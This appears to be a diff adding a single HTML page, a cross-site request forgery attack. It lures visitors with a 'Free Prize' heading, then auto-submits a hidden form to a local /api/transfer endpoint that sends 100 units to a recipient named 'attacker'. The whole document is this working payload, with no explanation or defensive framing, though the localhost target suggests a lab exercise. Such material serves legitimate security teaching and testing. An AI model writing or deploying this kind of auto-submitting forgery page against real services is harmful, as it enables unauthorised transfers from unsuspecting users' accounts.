@@ -1,0 +1,15 @@
+<html>
+  <body>
+    <h1>Free Prize 🎁</h1>
+
+    <form id="f" action="http://127.0.0.1:5000/api/transfer" method="POST">
+      <input type="hidden" name="to" value="attacker">
+      <input type="hidden" name="amount" value="100">
+    </form>
+
+    <script>
+      document.getElementById("f").submit();
+    </script>
+
+  </body>
+</html>
